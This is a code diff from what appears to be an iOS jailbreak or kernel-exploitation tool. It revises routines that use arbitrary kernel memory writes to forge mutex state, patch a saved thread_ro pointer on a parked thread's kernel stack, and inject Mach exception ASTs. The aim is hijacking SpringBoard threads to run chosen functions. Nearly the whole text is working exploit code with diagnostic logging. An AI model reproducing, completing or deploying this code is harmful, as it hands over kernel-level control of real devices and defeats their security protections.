-    st.__pc = (uint64_t)(uintptr_t)callFn;
-    st.__lr = RC_FAKE_LR;
-    st.__x[0] = dummyPort;
-    st.__x[1] = RC_INSTALL_MASK;
-    st.__x[2] = exPort;
-    st.__x[3] = RC_EXC_BEHAVIOR;
-    st.__x[4] = ARM_THREAD_STATE64;
-    rc_reply(&bootExc, &st);
 
-    // --- decide whether the syscall thread actually blocked ---------------
-    // If the MIG wrapper returns on its own (validation failure or the lock
-    // was taken), the thread resumes at RC_FAKE_LR and faults on callMon.
-    // A message here means there is no blocked frame to patch.
-    usleep(150000);
-    rc_exception_message early;
-    BOOL earlyFault = callMon && rc_wait_exception(callMon, &early, 400);
-    NSLog(@"[rc] install: post-reply fault=%d pc=%#llx lr=%#llx", earlyFault,
-          earlyFault ? early.threadState.__pc : 0,
-          earlyFault ? early.threadState.__lr : 0);
+    // The atomic owner store needs the ANE bulk session. No waiter exists yet.
+    // Restore the stable socket carrier before resuming the syscall thread so
+    // every time-critical stack read, retarget store, and unlock is fast.
+    NSString *sessionError = nil;
+    if (!RCBulkSessionEnd(&sessionError)) {
+        krw_kwrite64_exact(dummyThread + RC_THREAD_MUTEX_DATA, 0);
+        rc_mutex_wake_cancel(wake);
+        pthread_cancel(callPt);
+        NSLog(@"[rc] install: socket transition failed: %@", sessionError);
+        return NO;
+    }
+
+    // The helper already has a signed entry state. Resume it once so it enters
+    // thread_set_exception_ports and parks on the forged dummy mutex.
+    kern_return_t resKr = thread_resume(callPort);
+    NSLog(@"[rc] install: helper resume=%#x", resKr);
+    if (resKr != KERN_SUCCESS) {
+        uint64_t clear = 0;
+        krw_kwritebuf(dummyThread + RC_THREAD_MUTEX_DATA, &clear, 8);
+        rc_mutex_wake_cancel(wake);
+        pthread_cancel(callPt);
+        RCBulkSessionBegin(NULL);
+        return NO;
+    }
+    usleep(550000);
 
     // --- redirect the tro local (x27) in the blocked thread's saved state --
     // thread_set_exception_ports_internal keeps tro = get_thread_ro(dummy)
     // in x27 across the blocking lck_mtx_lock; struct arm_kernel_saved_state
-    // stores x27 at kstackptr+0x40.  Wait until that slot actually holds the
-    // needle: if the syscall thread is still spinning before it parks, the
-    // saved state is stale and an early patch would be overwritten.  Only
-    // 8-byte reads of the stack are used; a 4 KB bulk read wedges the carrier.
+    // stores x27 at kstackptr+0x40. Wait until the helper parks, then search
+    // only its assigned 16,384-byte kernel stack. An early patch while the
+    // helper is still running would be overwritten.
     uint64_t kstack = 0;
     uint64_t slot = 0;
+    uint64_t savedTro = 0;
     BOOL needle = NO;
-    for (int i = 0; i < 10 && !needle; i++) {
+    for (int i = 0; i < 3 && !needle; i++) {
         if (i) usleep(200000);
         uint64_t ks = rc_stack_saved_state(callThread);
         if (!ks) continue;
+        uint64_t currentDummyTro = rc_tro_of(dummyThread);
+        if (!currentDummyTro) continue;
         kstack = ks;
-        if (!slot) slot = rc_find_spilled_tro(ks);
+        if (!slot) {
+            slot = rc_find_spilled_tro(ks, dummyTro, currentDummyTro,
+                                       &savedTro);
+        }
         uint64_t reg = rc64_safe(ks + 0x40);
         uint64_t spilled = slot ? rc64_safe(slot) : 0;
         NSLog(@"[rc] install: iter %d kstack=%#llx x27=%#llx slot=%#llx "
               "spill=%#llx", i, ks, reg, slot, spilled);
-        if (spilled == dummyTro) {
+        if (slot && spilled == savedTro &&
+            rc_kptr_ok(rc_unpac_ptr(spilled))) {
             needle = YES;
-        } else if (reg == dummyTro) {
+        } else if (rc_matches_dummy_tro(reg, dummyTro, currentDummyTro)) {
             slot = ks + 0x40;
+            savedTro = reg;
             needle = YES;
         }
     }
     BOOL patched = NO;
     if (needle) {
-        patched = rc_patch_slot(slot, dummyTro, targetTro);
+        patched = rc_patch_slot(slot, savedTro, targetTro);
         NSLog(@"[rc] install: slot after patch=%#llx", rc64_safe(slot));
     } else {
         NSLog(@"[rc] install: needle not on stack, skipping patch");
@@ -694,8 +810,33 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     NSLog(@"[rc] install: patched=%d", patched);
 
     // --- release + kick + verify -------------------------------------------
-    uint64_t relQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
-    relQword = (relQword & 0xffffffff00000000ULL) | RC_LOCK_RELEASE;
+    // The helper owns this mutex transition. Its low 32-bit word must contain
+    // the dedicated owner's thread ID plus NEEDS_WAKEUP, and both 32-bit tail
+    // fields must be zero. Only that fully parked state permits the ownerless
+    // handoff below. A different value can mean the helper is still racing
+    // into the lock, so changing it would leave an unowned waiter.
+    uint64_t parkedQword = 0;
+    BOOL parked = NO;
+    for (unsigned attempt = 0; attempt < 3; ++attempt) {
+        parkedQword = rc64_safe(dummyThread + RC_THREAD_MUTEX_DATA);
+        uint32_t state = (uint32_t)parkedQword;
+        uint32_t owner = state & 0x0fffffff;
+        uint32_t flags = state & 0xf0000000;
+        uint32_t tails = (uint32_t)(parkedQword >> 32);
+        parked = owner == ownerCtid && flags == RC_LOCK_RELEASE && tails == 0;
+        if (parked) break;
+        usleep(20000);
+    }
+    NSLog(@"[rc] install: parked=%d mutex=%#llx", parked, parkedQword);
+    if (!parked) {
+        g_rcSessionUnsafe = 1;
+        NSLog(@"[rc] install: helper did not reach the safe parked state");
+        return NO;
+    }
+
+    // Replace the full 8-byte mutex word. Keeping the old waiter tail in its
+    // upper 4 bytes makes the dedicated owner block instead of waking it.
+    uint64_t relQword = RC_LOCK_RELEASE;
     int rr = -1;
     uint64_t relNow = 0;
     for (int attempt = 0; attempt < 4; attempt++) {
@@ -706,13 +847,14 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
     }
     kern_return_t kick = KERN_FAILURE;
     if ((relNow & 0xffffffffULL) == RC_LOCK_RELEASE) {
-        kick = thread_set_exception_ports(dummyPort, 0, exPort,
-            RC_EXC_BEHAVIOR, ARM_THREAD_STATE64);
+        NSLog(@"[rc] install: release verified, waking from owner thread");
+        kick = rc_mutex_wake_issue(wake);
     } else {
         g_rcSessionUnsafe = 1;
         NSLog(@"[rc] install: release verify failed, skipping kick");
     }
     NSLog(@"[rc] install: release r=%d now=%#llx kick=%#x", rr, relNow, kick);
+    if (kick != KERN_SUCCESS) g_rcSessionUnsafe = 1;
     if (slot) {
         NSLog(@"[rc] install: slot after kick=%#llx", rc64_safe(slot));
     }
@@ -725,14 +867,47 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro,
         // transport footprint minimal because model loads are flaky.
         usleep(700000);
         uint64_t actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
-        installed = rc_kptr_ok(actionsPtr);
+        installed = patched && kick == KERN_SUCCESS &&
+            rc_kptr_ok(actionsPtr);
         NSLog(@"[rc] install: actions ptr=%#llx installed=%d", actionsPtr,
               installed);
+    }
+    if (g_rcSessionUnsafe) return NO;
+    sessionError = nil;
+    if (!RCBulkSessionBegin(&sessionError)) {
+        NSLog(@"[rc] install: bulk session restore failed: %@", sessionError);
+        installed = NO;
     }
     return installed;
 }
 
 // --- guard injection -------------------------------------------------------
+
+// A running thread points to its current cpu_data object. The object points
+// back to the same active thread. Scan both bounded structures and accept only
+// that two-way relationship. cpu_pending_ast is 28 bytes after active_thread
+// in this XNU structure family.
+static BOOL rc_find_cpu_ast(uint64_t thread, uint64_t *cpuData,
+                            uint32_t *activeThread,
+                            uint32_t *pendingAST)
+{
+    for (unsigned attempt = 0; attempt < 20; ++attempt) {
+        for (uint32_t threadOffset = 0x180;
+             threadOffset <= 0x220; threadOffset += 8) {
+            uint64_t cpu = rc64_safe(thread + threadOffset);
+            if (!rc_kptr_ok(cpu)) continue;
+            for (uint32_t active = 0x20; active <= 0x50; active += 8) {
+                if (rc64_safe(cpu + active) != thread) continue;
+                *cpuData = cpu;
+                *activeThread = active;
+                *pendingAST = active + 0x1c;
+                return YES;
+            }
+        }
+        usleep(5000);
+    }
+    return NO;
+}
 
 static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
 {
@@ -772,11 +947,9 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
           rc32_safe(thread + RC_THREAD_EXC_OSREASON + 4),
           rc64_safe(thread + RC_THREAD_EXC_CODE),
           rc64_safe(thread + RC_THREAD_EXC_SUBCODE));
-    // Set AST_MACH_EXCEPTION on the thread and propagate it to the target
-    // CPU's pending mask, mirroring ast_propagate (24B156: thread.machine.
-    // cpuDatap at thread+0x1b0, cpu_data.cpu_pending_ast at +0x4c,
-    // cpu_data.active_thread at +0x30).  Without the CPU kick a userspace-
-    // spinning thread never runs ast_taken, so the guard is never delivered.
+    // Set AST_MACH_EXCEPTION on the thread and propagate it to the live CPU's
+    // pending mask. Without the CPU kick, a userspace-spinning thread does not
+    // run ast_taken and does not deliver the guard.
     // Atomic unsigned-max on the qword below ast / pending_ast: ORing in the
     // high half only ever increases the value, so the carrier stores it
     // without a transient zero of the neighbouring active/ipc_active bits
@@ -790,20 +963,15 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     int r = krw_kmax64(thread + RC_THREAD_AST - 4, astNq);
     BOOL kicked = NO;
     uint64_t cpuData = 0, pendQ = 0, pendNq = 0;
+    uint32_t activeThread = 0, pendingAST = 0;
     uint32_t pending = 0, pendingNew = 0;
-    for (int i = 0; i < 20 && !kicked; i++) {
-        cpuData = rc64_safe(thread + RC_CPU_DATA_P);
-        if (rc_kptr_ok(cpuData) &&
-            rc64_safe(cpuData + RC_CPU_ACTIVE_THREAD) == thread) {
-            pendQ = rc64_safe(cpuData + RC_CPU_PENDING_AST - 4);
-            pending = (uint32_t)(pendQ >> 32);
-            pendingNew = pending | RC_AST_MACH_EXCEPTION;
-            pendNq = pendQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
-            int pr = krw_kmax64(cpuData + RC_CPU_PENDING_AST - 4, pendNq);
-            kicked = (pr == 0);
-            break;
-        }
-        usleep(5000);
+    if (rc_find_cpu_ast(thread, &cpuData, &activeThread, &pendingAST)) {
+        pendQ = rc64_safe(cpuData + pendingAST - 4);
+        pending = (uint32_t)(pendQ >> 32);
+        pendingNew = pending | RC_AST_MACH_EXCEPTION;
+        pendNq = pendQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
+        int pr = krw_kmax64(cpuData + pendingAST - 4, pendNq);
+        kicked = (pr == 0);
     }
     (void)pendingNew;
     // The spinning target can consume the AST (and clear it) between the
@@ -812,7 +980,7 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task)
     uint32_t ast = rc32_safe(thread + RC_THREAD_AST);
     NSLog(@"[rc] guard: ast=%#x r=%d cpu=%#llx active=%#llx pend=%#x kicked=%d "
           "code=%#llx", ast, r, cpuData,
-          rc_kptr_ok(cpuData) ? rc64_safe(cpuData + RC_CPU_ACTIVE_THREAD) : 0,
+          rc_kptr_ok(cpuData) ? rc64_safe(cpuData + activeThread) : 0,
           pending, kicked, code);
     return r == 0;
 }
@@ -966,7 +1134,8 @@ static uint64_t rc_session_call_core(rc_session *s, uint64_t fn,
     rc_thread_state64 st = exc.threadState;
     for (int i = 0; i < nargs && i < 8; i++) st.__x[i] = args[i];
     for (int i = 0; i < ndata && i < 10; i++) st.__x[19 + i] = data19[i];
-    st.__pc = fn;
+    uint64_t pc = rc_callable_address(fn);
+    st.__pc = pc;
     st.__lr = RC_FAKE_LR;
     if (!rc_target_clear_in_mach_exception(s->thread)) {
         NSLog(@"[rc] call: cannot clear TH_IN_MACH_EXCEPTION; aborting call");
@@ -980,7 +1149,7 @@ static uint64_t rc_session_call_core(rc_session *s, uint64_t fn,
     s->havePending = YES;
     uint64_t ret = exc2.threadState.__x[0];
     BOOL clean = ((exc2.threadState.__pc & 0xFFFFFFFFFFULL) == RC_FAKE_LR);
-    NSLog(@"[rc] call: fn=%#llx ret=%#llx pc=%#llx%s", fn, ret,
+    NSLog(@"[rc] call: fn=%#llx ret=%#llx pc=%#llx%s", pc, ret,
           exc2.threadState.__pc, clean ? "" : " (unexpected fault)");
     return ret;
 }
@@ -1085,89 +1254,6 @@ static uint64_t rc_msg(rc_session *s, uint64_t recv, const char *sel,
 #define RC_TABLE_MAX     0x140
 #define RC_PHASE_PAUSE_US (12 * 1000 * 1000ULL)
 
-// kern.bootsessionuuid is withheld from third-party apps on this build, so the
-// cache boot key uses the exact kern.boottime tuple instead.
-static NSString *rc_boot_uuid(void)
-{
-    static NSString *uuid;
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{
-        struct timeval bt = {0};
-        size_t size = sizeof(bt);
-        if (sysctlbyname("kern.boottime", &bt, &size, NULL, 0) == 0 &&
-            bt.tv_sec > 0) {
-            uuid = [NSString stringWithFormat:@"bt-%lld-%06d",
-                (long long)bt.tv_sec, (int)bt.tv_usec];
-        }
-        if (!uuid.length) uuid = @"";
-    });
-    return uuid;
-}
-
-static NSString *rc_sb_cache_path(void)
-{
-    return [NSHomeDirectory()
-        stringByAppendingPathComponent:@"Documents/sb_proc.plist"];
-}
-
-// SpringBoard's pid from the live kern.proc.all list.  -1 when unavailable
-// (sandbox) so the caller falls back to a list walk instead of trusting a
-// cached kernel pointer.
-static int32_t rc_live_pid_by_name(const char *name)
-{
-    int mib[4] = { CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0 };
-    size_t len = 0;
-    if (sysctl(mib, 4, NULL, &len, NULL, 0) != 0 || len == 0 ||
-        len > 4 * 1024 * 1024) {
-        return -1;
-    }
-    void *buf = malloc(len);
-    if (!buf) return -1;
-    if (sysctl(mib, 4, buf, &len, NULL, 0) != 0) {
-        free(buf);
-        return -1;
-    }
-    int32_t found = -1;
-    size_t count = len / sizeof(struct kinfo_proc);
-    struct kinfo_proc *kp = (struct kinfo_proc *)buf;
-    for (size_t i = 0; i < count; i++) {
-        if (strncmp(kp[i].kp_proc.p_comm, name, 16) == 0) {
-            found = kp[i].kp_proc.p_pid;
-            break;
-        }
-    }
-    free(buf);
-    return found;
-}
-
-// A cached proc/task/thread tree is only safe to touch while it belongs to the
-// live SpringBoard.  After a respawn (respring) the old proc structs are freed;
-// the slab can be reclaimed and unmapped, and a bulk read aimed at one of those
-// addresses panics the kernel in host_statistics64 (observed 23:18,
-// far 0xffffffe4e00cc790).  The p_comm check cannot see this because freed
-// memory often still spells the old name, so require a live pid identity match
-// and perform NO kernel read on the cache path.
-static uint64_t rc_cached_sb_proc(void)
-{
-    NSDictionary *cache =
-        [NSDictionary dictionaryWithContentsOfFile:rc_sb_cache_path()];
-    if (![cache[@"boot"] isEqualToString:rc_boot_uuid()]) return 0;
-    uint64_t proc = [cache[@"proc"] unsignedLongLongValue];
-    int32_t cachedPid = [cache[@"pid"] intValue];
-    if (!rc_kptr_ok(proc) || cachedPid <= 0) return 0;
-    int32_t livePid = rc_live_pid_by_name("SpringBoard");
-    if (livePid <= 0 || livePid != cachedPid) return 0;
-    return proc;
-}
-
-static void rc_store_sb_proc(uint64_t proc, int32_t pid)
-{
-    if (!rc_kptr_ok(proc) || pid <= 0) return;
-    NSDictionary *cache = @{ @"boot": rc_boot_uuid(), @"proc": @(proc),
-                             @"pid": @(pid) };
-    [cache writeToFile:rc_sb_cache_path() atomically:YES];
-}
-
 int rc_run(void (^progress)(NSInteger stage))
 {
     int ok = 0;
@@ -1175,50 +1261,22 @@ int rc_run(void (^progress)(NSInteger stage))
     jbinfo_initialize_boot_constants();
     if (progress) progress(0);
 
-    uint64_t proc = rc_cached_sb_proc();
-    BOOL fromCache = proc != 0;
-    if (proc) {
-        NSLog(@"[rc] demo: SpringBoard proc from cache=%#llx", proc);
-    } else {
-        proc = rc_proc_by_name("SpringBoard");
-    }
+    pid_t livePid = RCDemoPIDForName("SpringBoard");
+    uint64_t proc = rc_proc_by_name("SpringBoard");
     if (!proc) {
         NSLog(@"[rc] demo: SpringBoard not found");
         return -1;
     }
-    // A cached proc can outlive the SpringBoard it pointed at (respring in the
-    // same boot leaves a freed struct with the old name).  The cache path is
-    // pid-validated; this is the second guard for a mid-boot respawn race: if
-    // the address no longer yields a valid thread/tro, drop the cache and walk.
-    uint64_t task = 0, thread = 0, tro = 0;
-    uint32_t pid = 0;
-    int n = 0;
-    for (int attempt = 0; attempt < 2; attempt++) {
-        task = proc_task(proc);
-        pid = rc32_safe(proc +
-            (koffsetof(proc, pid) ? koffsetof(proc, pid) : 0x60));
-        uint64_t threads[16];
-        n = rc_task_threads2(task, threads, 16);
-        thread = n > 0 ? threads[0] : 0;
-        tro = thread ? rc_tro_of(thread) : 0;
-        NSLog(@"[rc] demo: proc=%#llx task=%#llx pid=%u threads=%d tro=%#llx",
-              proc, task, pid, n, tro);
-        if (n >= 1 && tro) {
-            rc_store_sb_proc(proc, (int32_t)pid);
-            break;
-        }
-        if (!fromCache) break;
-        NSLog(@"[rc] demo: cached SpringBoard proc is stale; walking allproc");
-        [[NSFileManager defaultManager] removeItemAtPath:rc_sb_cache_path()
-                                                   error:NULL];
-        fromCache = NO;
-        proc = rc_proc_by_name("SpringBoard");
-        if (!proc) {
-            NSLog(@"[rc] demo: SpringBoard not found after cache drop");
-            return -1;
-        }
-    }
-    if (n < 1 || !tro) return -1;
+    uint64_t task = proc_task(proc);
+    uint32_t pid = rc32_safe(proc + RC_LAYOUT->proc_pid);
+    uint64_t threads[16];
+    int n = rc_task_threads2(task, threads, 16);
+    uint64_t thread = n > 0 ? threads[0] : 0;
+    uint64_t tro = thread ? rc_tro_of(thread) : 0;
+    NSLog(@"[rc] demo: proc=%#llx task=%#llx pid=%u threads=%d tro=%#llx",
+          proc, task, pid, n, tro);
+    if (n < 1 || !tro || pid != (uint32_t)livePid ||
+        RCDemoPIDForName("SpringBoard") != livePid) return -1;
 
     g_rcMsgSend = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "objc_msgSend");
     uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
